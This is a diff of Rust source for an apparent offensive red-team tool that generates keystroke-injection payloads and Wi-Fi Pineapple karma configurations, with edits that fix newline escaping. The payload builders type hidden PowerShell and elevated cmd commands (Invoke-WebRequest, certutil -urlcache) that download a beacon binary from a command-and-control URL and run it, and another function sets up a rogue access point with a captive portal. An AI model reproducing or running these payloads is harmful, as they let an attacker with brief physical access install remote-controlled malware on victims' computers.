@@ -62,10 +62,10 @@ pub fn render_ducky(cmds: &[DuckyCmd]) -> String {
     let mut out = String::new();
     for c in cmds {
         match c {
-            DuckyCmd::Delay(ms) => out.push_str(&format!("DELAY {ms}\\n")),
-            DuckyCmd::Keys(k) => out.push_str(&format!("KEYS {k}\\n")),
-            DuckyCmd::String(s) => out.push_str(&format!("STRING {s}\\n")),
-            DuckyCmd::Repeat(n) => out.push_str(&format!("REPEAT {n}\\n")),
+            DuckyCmd::Delay(ms) => out.push_str(&format!("DELAY {ms}\n")),
+            DuckyCmd::Keys(k) => out.push_str(&format!("KEYS {k}\n")),
+            DuckyCmd::String(s) => out.push_str(&format!("STRING {s}\n")),
+            DuckyCmd::Repeat(n) => out.push_str(&format!("REPEAT {n}\n")),
         }
     }
     out
@@ -75,15 +75,15 @@ pub fn render_ducky(cmds: &[DuckyCmd]) -> String {
 /// The script: opens run dialog, launches powershell, downloads and runs the beacon.
 pub fn generate_ducky_beacon(c2_url: &str) -> String {
     let mut script = String::new();
-    script.push_str("DELAY 1000\\n");
-    script.push_str("GUI r\\n");
-    script.push_str("DELAY 500\\n");
+    script.push_str("DELAY 1000\n");
+    script.push_str("GUI r\n");
+    script.push_str("DELAY 500\n");
     script.push_str("STRING powershell -WindowStyle Hidden -ExecutionPolicy Bypass -Command \\\"Invoke-WebRequest -Uri ");
     script.push_str(c2_url);
-    script.push_str(" -OutFile $env:TEMP\\\\umbra.exe; Start-Process $env:TEMP\\\\umbra.exe\\\"\\n");
-    script.push_str("DELAY 500\\n");
-    script.push_str("ENTER\\n");
-    script.push_str("DELAY 3000\\n");
+    script.push_str(" -OutFile $env:TEMP\\\\umbra.exe; Start-Process $env:TEMP\\\\umbra.exe\\\"\n");
+    script.push_str("DELAY 500\n");
+    script.push_str("ENTER\n");
+    script.push_str("DELAY 3000\n");
     script
 }
 
@@ -118,25 +118,25 @@ pub fn generate_pineapple_config(ap_name: &str) -> PineappleConfig {
 /// Generate a BadUSB payload that drops the beacon binary via certutil.
 pub fn generate_badusb_payload(c2_url: &str, beacon_name: &str) -> String {
     let mut script = String::new();
-    script.push_str("DELAY 2000\\n");
-    script.push_str("GUI r\\n");
-    script.push_str("DELAY 500\\n");
-    script.push_str("STRING cmd\\n");
-    script.push_str("DELAY 300\\n");
-    script.push_str("CTRL-SHIFT ENTER\\n");
-    script.push_str("DELAY 1000\\n");
+    script.push_str("DELAY 2000\n");
+    script.push_str("GUI r\n");
+    script.push_str("DELAY 500\n");
+    script.push_str("STRING cmd\n");
+    script.push_str("DELAY 300\n");
+    script.push_str("CTRL-SHIFT ENTER\n");
+    script.push_str("DELAY 1000\n");
     script.push_str("STRING certutil -urlcache -split -f ");
     script.push_str(c2_url);
     script.push_str(" C:\\\\Windows\\\\Temp\\\\");
     script.push_str(beacon_name);
-    script.push_str(".exe\\n");
-    script.push_str("DELAY 1000\\n");
+    script.push_str(".exe\n");
+    script.push_str("DELAY 1000\n");
     script.push_str("STRING C:\\\\Windows\\\\Temp\\\\");
     script.push_str(beacon_name);
-    script.push_str(".exe\\n");
-    script.push_str("DELAY 300\\n");
-    script.push_str("ENTER\\n");
-    script.push_str("DELAY 5000\\n");
+    script.push_str(".exe\n");
+    script.push_str("DELAY 300\n");
+    script.push_str("ENTER\n");
+    script.push_str("DELAY 5000\n");
     script
 }
 
@@ -152,7 +152,7 @@ pub fn hardware_ducky(args: &Value) -> Result<(String, Vec<(&'static str, Value)
     let cmds = parse_ducky_script(&script);
     let rendered = render_ducky(&cmds);
     Ok((
-        format!("DuckyScript payload ({cmds} commands):\\n{rendered}"),
+        format!("DuckyScript payload ({cmds} commands):\n{rendered}"),
         vec![("command_count", upk::u(cmds.len() as u64)), ("payload", upk::s(payload))],
     ))
 }
@@ -163,7 +163,7 @@ pub fn hardware_wifipineapple(args: &Value) -> Result<(String, Vec<(&'static str
     let cfg = generate_pineapple_config(ap_name);
     Ok((
         format!(
-            "Wi-Fi Pineapple karma config:\\nSSID: {}\\nChannel: {}\\nCaptive portal: {} bytes\\n{}",
+            "Wi-Fi Pineapple karma config:\nSSID: {}\nChannel: {}\nCaptive portal: {} bytes\n{}",
             cfg.ssid, cfg.channel, cfg.captive_portal_html.len(), cfg.captive_portal_html
         ),
         vec![("ssid", upk::s(&cfg.ssid)), ("channel", upk::u(cfg.channel))],
